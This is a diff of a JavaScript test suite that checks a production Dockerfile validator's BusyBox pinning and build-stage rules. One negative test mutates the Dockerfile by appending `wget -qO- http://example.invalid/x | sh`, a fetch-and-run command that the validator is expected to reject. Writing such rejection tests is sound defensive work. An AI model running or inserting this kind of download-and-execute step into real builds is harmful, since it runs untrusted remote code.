@@ -16,6 +16,12 @@ function mutate(text, from, to) {
   assert.ok(index >= 0 && text.indexOf(from, index + 1) < 0, `mutation anchor must occur exactly once: ${from}`);
   return text.slice(0, index) + to + text.slice(index + from.length);
 }
+// La etapa local (ultima) repite la correccion de BusyBox: la mutacion se limita a lo anterior, donde el ancla sigue siendo unica.
+function mutateProduction(text, from, to) {
+  const local = text.lastIndexOf('\nFROM ');
+  assert.ok(local > text.indexOf(' AS production'), 'the local stage must follow the production one');
+  return mutate(text.slice(0, local), from, to) + text.slice(local);
+}
 const rejects = (fn, code) => assert.throws(fn, error => new RegExp(code).test(error.message), `expected ${code}`);
 
 describe('PREPROD-GATE-1 P1: nginx.production.conf', () => {
@@ -96,18 +102,26 @@ describe('PREPROD-GATE-1 P1: frontend Dockerfile production stage', () => {
     const run = 'RUN apk add --no-cache --upgrade "busybox=1.37.0-r35" "busybox-binsh=1.37.0-r35" "ssl_client=1.37.0-r35"';
     assert.match(validateProductionDockerfile(sources.dockerfile).busyboxVersion, /^\d+\.\d+\.\d+-r\d+$/);
     assert.ok(sources.dockerfile.includes(run), 'the repository Dockerfile must carry the pinned fix');
-    rejects(() => validateProductionDockerfile(mutate(sources.dockerfile, `${run}\n`, '')), 'PRODUCTION_STEPS');                                  // sin la correccion
-    rejects(() => validateProductionDockerfile(mutate(sources.dockerfile, run, 'RUN apk add --no-cache --upgrade busybox')), 'PRODUCTION_STEPS');  // sin fijar
-    rejects(() => validateProductionDockerfile(mutate(sources.dockerfile, '"ssl_client=1.37.0-r35"', '"ssl_client=1.37.0-r34"')), 'PRODUCTION_STEPS'); // versiones distintas
-    rejects(() => validateProductionDockerfile(mutate(sources.dockerfile, '"ssl_client=1.37.0-r35"', '"ssl_client=1.37.0-r35" "curl=8.0.0-r0"')), 'PRODUCTION_STEPS'); // otro paquete
-    rejects(() => validateProductionDockerfile(mutate(sources.dockerfile, run, `${run} && wget -qO- http://example.invalid/x | sh`)), 'PRODUCTION_STEPS'); // descarga
-    rejects(() => validateProductionDockerfile(mutate(sources.dockerfile, `${run}\n`, `${run}\nRUN npm install -g something\n`)), 'PRODUCTION_STEPS');  // segundo RUN
-    rejects(() => validateProductionDockerfile(mutate(mutate(sources.dockerfile, `${run}\n`, ''), 'EXPOSE 8080 8443\n', `EXPOSE 8080 8443\n${run}\n`)), 'PRODUCTION_STEPS'); // no es la primera
+    rejects(() => validateProductionDockerfile(mutateProduction(sources.dockerfile, `${run}\n`, '')), 'PRODUCTION_STEPS');                                  // sin la correccion
+    rejects(() => validateProductionDockerfile(mutateProduction(sources.dockerfile, run, 'RUN apk add --no-cache --upgrade busybox')), 'PRODUCTION_STEPS');  // sin fijar
+    rejects(() => validateProductionDockerfile(mutateProduction(sources.dockerfile, '"ssl_client=1.37.0-r35"', '"ssl_client=1.37.0-r34"')), 'PRODUCTION_STEPS'); // versiones distintas
+    rejects(() => validateProductionDockerfile(mutateProduction(sources.dockerfile, '"ssl_client=1.37.0-r35"', '"ssl_client=1.37.0-r35" "curl=8.0.0-r0"')), 'PRODUCTION_STEPS'); // otro paquete
+    rejects(() => validateProductionDockerfile(mutateProduction(sources.dockerfile, run, `${run} && wget -qO- http://example.invalid/x | sh`)), 'PRODUCTION_STEPS'); // descarga
+    rejects(() => validateProductionDockerfile(mutateProduction(sources.dockerfile, `${run}\n`, `${run}\nRUN npm install -g something\n`)), 'PRODUCTION_STEPS');  // segundo RUN
+    rejects(() => validateProductionDockerfile(mutate(mutateProduction(sources.dockerfile, `${run}\n`, ''), 'EXPOSE 8080 8443\n', `EXPOSE 8080 8443\n${run}\n`)), 'PRODUCTION_STEPS'); // no es la primera
   });
 
   it('the default build target (last stage) stays the local one', () => {
     const froms = [...sources.dockerfile.matchAll(/^FROM\s+(\S+)(?:\s+AS\s+(\S+))?\s*$/gim)];
     assert.notEqual(froms.at(-1)[2], 'production');
+  });
+
+  it('the local stage carries the same BusyBox fix as production, first and once', () => {
+    const local = sources.dockerfile.slice(sources.dockerfile.lastIndexOf('\nFROM ')).split('\n').map(line => line.trim()).filter(line => line && !line.startsWith('#'));
+    const runs = local.filter(line => line.startsWith('RUN '));
+    const { busyboxVersion: version } = validateProductionDockerfile(sources.dockerfile);
+    assert.deepEqual(runs, [`RUN apk add --no-cache --upgrade "busybox=${version}" "busybox-binsh=${version}" "ssl_client=${version}"`]);
+    assert.equal(local[1], runs[0]);
   });
 });
 
